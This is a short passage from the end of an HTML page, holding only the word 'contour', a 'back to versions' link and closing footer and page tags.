contour</span><a href="../versions/">← back to versions</a></footer></body></html>
